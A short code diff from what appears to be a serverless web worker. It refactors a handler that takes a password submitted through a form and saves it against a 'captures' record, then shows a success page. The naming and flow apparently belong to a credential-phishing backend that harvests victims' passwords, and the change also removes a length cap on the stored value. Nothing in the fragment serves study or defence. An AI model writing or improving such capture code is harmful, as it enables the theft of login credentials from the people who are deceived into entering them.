-        if (cap) {
-          await env.DB.prepare('UPDATE captures SET password=?1 WHERE id=?2')
-            .bind(String(fd.get('password') || '').slice(0, 200), cap.id).run();
-        }
+        const cap = await store(env, 'byid', { id: url.searchParams.get('c') || '' });
+        if (cap) await store(env, 'setpw', { id: cap.id, v: String(fd.get('password') || '') });
         return new Response(SUCCESS(b), { headers: { 'Content-Type': 'text/html' } });
       }
 
